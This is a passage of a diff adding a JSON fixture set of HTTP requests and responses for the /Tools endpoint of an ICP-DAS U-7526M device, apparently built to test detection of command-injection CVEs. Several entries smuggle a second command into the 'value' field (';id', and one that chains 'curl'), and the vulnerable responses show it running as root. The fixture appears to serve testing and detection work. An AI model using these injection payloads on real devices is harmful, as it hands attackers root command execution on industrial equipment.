+   "response_body": "{\"command\":\"WebAllCommand.sh curl http://10.30.1.1/;id\",\"function\":\"curl\",\"output\":\"WebAllCommand.sh: curl http://10.30.1.1/\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "8c33176c08e520585de322b6105b3bad91e80e4637313dd90446da58e9f47b90"
+  },
+  {
+   "method": "GET",
+   "target": "/Tools?function=generate_https_certificate&value=u7526m",
+   "variants": [
+    "tools_api_route"
+   ],
+   "note": "a clean certificate call (the CVE-2026-128813 function)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh generate_https_certificate u7526m\",\"function\":\"generate_https_certificate\",\"output\":\"WebAllCommand.sh: generate_https_certificate u7526m\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh generate_https_certificate 'u7526m'\",\"function\":\"generate_https_certificate\",\"output\":\"WebAllCommand.sh: generate_https_certificate u7526m\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh generate_https_certificate u7526m\",\"function\":\"generate_https_certificate\",\"output\":\"WebAllCommand.sh: generate_https_certificate u7526m\\n\",\"status\":\"ok\"}",
+   "response_sha256": "ce8f4b97e86487c0bb8534190e6d83c3dda5ada89b743821aa416a0c0e91676e"
+  },
+  {
+   "method": "GET",
+   "target": "/Tools?function=test_line&value=1",
+   "variants": [
+    "tools_api_route"
+   ],
+   "note": "a clean test_line call (the CVE-2026-128815 function)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh test_line 1\",\"function\":\"test_line\",\"output\":\"WebAllCommand.sh: test_line 1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh test_line '1'\",\"function\":\"test_line\",\"output\":\"WebAllCommand.sh: test_line 1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh test_line 1\",\"function\":\"test_line\",\"output\":\"WebAllCommand.sh: test_line 1\\n\",\"status\":\"ok\"}",
+   "response_sha256": "b18f451bbb33b5b8c54143364bd23cdabfa7ff5c816ff932c11baa3563dc1b33"
+  },
+  {
+   "method": "GET",
+   "target": "/tools?function=ping&value=x;id",
+   "variants": [
+    "tools_api_route"
+   ],
+   "note": "the lowercase spelling of the same request: the gateway folds case, the fixture set has to carry it",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x;id'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x;id\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "e27b23af9eb2fa0b2f1d96a58d8bfcfd204251c64a6cf00e793c0bb682ed2597"
+  },
+  {
+   "method": "POST",
+   "target": "/Tools",
+   "variants": [
+    "tools_api_route",
+    "tools_api_function_body"
+   ],
+   "note": "the same call as a form POST, which is what the web UI's Tools page sends",
+   "body": "function=ping&value=x%3Bid",
+   "content_type": "application/x-www-form-urlencoded; charset=utf-8",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x;id'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x;id\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "e27b23af9eb2fa0b2f1d96a58d8bfcfd204251c64a6cf00e793c0bb682ed2597"
+  },
+  {
+   "method": "POST",
+   "target": "/Tools",
+   "variants": [
+    "tools_api_route",
+    "tools_api_function_body"
+   ],
+   "note": "the set_hostname tool posted the same way, so the marker is not tied to one tool",
+   "body": "function=set_hostname&value=u7526m%3Bid",
+   "content_type": "application/x-www-form-urlencoded; charset=utf-8",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh set_hostname u7526m;id\",\"function\":\"set_hostname\",\"output\":\"WebAllCommand.sh: set_hostname u7526m\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh set_hostname 'u7526m;id'\",\"function\":\"set_hostname\",\"output\":\"WebAllCommand.sh: set_hostname u7526m;id\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh set_hostname u7526m;id\",\"function\":\"set_hostname\",\"output\":\"WebAllCommand.sh: set_hostname u7526m\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "a2bcafa7476e5f36e212e79ca357f5594e21b9dcc34434064bd263ce072191d6"
+  },
+  {
+   "method": "POST",
+   "target": "/Tools",
+   "variants": [
+    "tools_api_route",
+    "tools_api_function_body"
+   ],
+   "note": "the clean ping posted: a parameter-name marker claims the clean bodies too, which is the cost of that marker",
+   "body": "function=ping&value=10.30.1.1",
+   "content_type": "application/x-www-form-urlencoded; charset=utf-8",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 10.30.1.1\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping '10.30.1.1'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping 10.30.1.1\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+   "response_sha256": "9d2fa032784d4cacda7391b11952b0809370ed55dc7b1f0501877a181ac8d0f2"
+  }
+ ]
+}
